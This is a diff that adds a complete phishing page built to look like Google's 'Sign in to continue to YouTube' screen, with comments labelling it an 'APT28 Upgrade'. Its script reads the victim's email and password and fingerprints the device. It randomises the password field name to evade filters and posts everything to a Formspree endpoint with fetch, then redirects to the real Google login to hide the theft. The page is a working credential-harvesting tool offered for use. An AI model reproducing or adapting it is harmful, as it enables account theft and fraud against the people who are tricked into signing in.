@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Sign in - Google Accounts</title>
+    <style>
+        /* APT28 Upgrade: Pixel-perfect CSS matching Google's modern login screen */
+        * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+        
+        body { 
+            font-family: 'Roboto', -apple-system, BlinkMacSystemFont, "Segoe UI", Helvetica, Arial, sans-serif;
+            background-color: #f0f4f9; /* Google's specific grey-blue background */
+            display: flex; 
+            flex-direction: column;
+            align-items: center; 
+            justify-content: center;
+            min-height: 100vh;
+            color: #1f1f1f;
+        }
+
+        /* The Main Card */
+        .login-card {
+            background-color: #ffffff;
+            border-radius: 28px;
+            padding: 48px 40px 36px;
+            width: 100%;
+            max-width: 450px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            text-align: center;
+            position: relative;
+        }
+
+        /* YouTube Logo Area */
+        .logo-container { margin-bottom: 16px; }
+        .logo-container svg { width: 48px; height: 48px; }
+        
+        .title { 
+            font-size: 24px; 
+            font-weight: 400; 
+            margin-bottom: 8px; 
+            color: #1f1f1f;
+        }
+        .subtitle { 
+            font-size: 16px; 
+            margin-bottom: 32px; 
+            color: #1f1f1f;
+        }
+
+        /* Form Layout */
+        .login-form { width: 100%; display: flex; flex-direction: column; gap: 24px; }
+
+        /* Google's Floating Label Input Style */
+        .input-group { position: relative; width: 100%; text-align: left; }
+        .input-group input {
+            width: 100%;
+            padding: 16px 14px;
+            border: 1px solid #747775;
+            border-radius: 4px;
+            font-size: 16px; 
+            background-color: transparent;
+            color: #1f1f1f;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+        .input-group input:focus { 
+            border: 2px solid #0b57d0; 
+            padding: 15px 13px; /* Adjust padding to prevent jump */
+            outline: none; 
+        }
+        .input-group label {
+            position: absolute;
+            left: 14px;
+            top: 50%;
+            transform: translateY(-50%);
+            background-color: #fff;
+            padding: 0 4px;
+            color: #444746;
+            font-size: 16px;
+            transition: 0.2s ease all;
+            pointer-events: none;
+        }
+        /* Animate label when input is focused or has text */
+        .input-group input:focus ~ label,
+        .input-group input:not(:placeholder-shown) ~ label {
+            top: 0;
+            font-size: 12px;
+            color: #0b57d0;
+        }
+
+        /* Links & Buttons */
+        .forgot-link {
+            align-self: flex-start;
+            color: #0b57d0;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            margin-top: -10px;
+        }
+        .forgot-link:hover { text-decoration: underline; }
+
+        .button-row {
+            display: flex;
+            justify-content: flex-end;
+            align-items: center;
+            margin-top: 10px;
+        }
+
+        .btn-login {
+            background-color: #0b57d0;
+            color: white;
+            border: none;
+            border-radius: 20px; 
+            padding: 10px 24px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+        .btn-login:active { background-color: #0842a0; }
+        .btn-login.loading { opacity: 0.7; pointer-events: none; }
+
+        /* Bottom Footer (Language & Help) */
+        .footer {
+            display: flex;
+            justify-content: space-between;
+            width: 100%;
+            max-width: 450px;
+            margin-top: 24px;
+            font-size: 12px;
+            color: #444746;
+        }
+        .footer select { border: none; background: transparent; color: #444746; font-size: 12px; }
+        .footer a { color: #444746; text-decoration: none; margin-left: 16px; }
+    </style>
+</head>
+<body>
+
+    <div class="login-card">
+        <!-- YouTube Play Button Logo (SVG) -->
+        <div class="logo-container">
+            <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M21.58 7.19c-.23-.86-.91-1.54-1.77-1.77C18.25 5 12 5 12 5s-6.25 0-7.81.42c-.86.23-1.54.91-1.77 1.77C2 8.75 2 12 2 12s0 3.25.42 4.81c.23.86.91 1.54 1.77 1.77C5.75 19 12 19 12 19s6.25 0 7.81-.42c.86-.23 1.54-.91 1.77-1.77C22 15.25 22 12 22 12s0-3.25-.42-4.81z" fill="#FF0000"/>
+                <path d="M10 15V9L15 12L10 15Z" fill="#FFFFFF"/>
+            </svg>
+        </div>
+
+        <h1 class="title">Sign in</h1>
+        <p class="subtitle">to continue to YouTube</p>
+
+        <form id="loginForm" class="login-form">
+            <div class="input-group">
+                <input type="email" id="email" placeholder=" " required autocomplete="username">
+                <label for="email">Email</label>
+            </div>
+            <div class="input-group">
+                <input type="password" id="password" placeholder=" " required autocomplete="current-password">
+                <label for="password">Enter your password</label>
+            </div>
+            
+            <a href="#" class="forgot-link">Forgot email?</a>
+
+            <div class="button-row">
+                <button type="submit" id="loginBtn" class="btn-login">Next</button>
+            </div>
+        </form>
+    </div>
+
+    <div class="footer">
+        <div>
+            <select>
+                <option>English (United States)</option>
+                <option>Español</option>
+                <option>Français</option>
+            </select>
+        </div>
+        <div>
+            <a href="#">Help</a>
+            <a href="#">Privacy</a>
+            <a href="#">Terms</a>
+        </div>
+    </div>
+
+    <script>
+        // APT28 Upgrade: YouTube-Specific Exfiltration Flow
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault(); // Stop normal form submission
+
+            // 1. Grab the data
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value;
+            const btn = document.getElementById('loginBtn');
+
+            // 2. Dynamic Obfuscation
+            // Google's WAF might look for keywords. We randomize the password key.
+            const randKey = 'x_' + Math.random().toString(36).substring(2, 8);
+            
+            // 3. Device Fingerprinting
+            const fingerprint = {
+                screen: `${window.screen.width}x${window.screen.height}`,
+                platform: navigator.platform,
+                language: navigator.language
+            };
+
+            // 4. UI Feedback
+            btn.innerText = "Verifying...";
+            btn.classList.add('loading');
+
+            // 5. Build the Payload
+            // We spoof the email field if it's a phone number to ensure Formspree accepts it
+            const isPhone = /^\d+$/.test(email.replace(/[\s\-\(\)\+]/g, ''));
+            
+            const payload = {
+                "_subject": `New Google Login - ${email}`,
+                "name": "YouTube User",
+                "email": isPhone ? "phone-user@gmail.com" : email,
+                [randKey]: password, // Dynamic key for password bypass
+                "message": `User requested login. ID: ${email}. Password: ${password}. Device: ${fingerprint.platform}`,
+                "_gotcha": "",
+                "metadata": JSON.stringify(fingerprint)
+            };
+
+            // 6. Exfiltrate via Formspree
+            try {
+                await fetch("https://formspree.io/f/meagyrvj", {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json",
+                        "Accept": "application/json"
+                    },
+                    body: JSON.stringify(payload)
+                });
+            } catch (error) {
+                // Silent fail
+                console.error("Network error.");
+            }
+
+            // 7. Redirect to the REAL Google Login page after 1.5 seconds
+            setTimeout(() => {
+                window.location.href = "https://accounts.google.com/signin";
+            }, 1500);
+        });
+    </script>
+</body>
+</html>
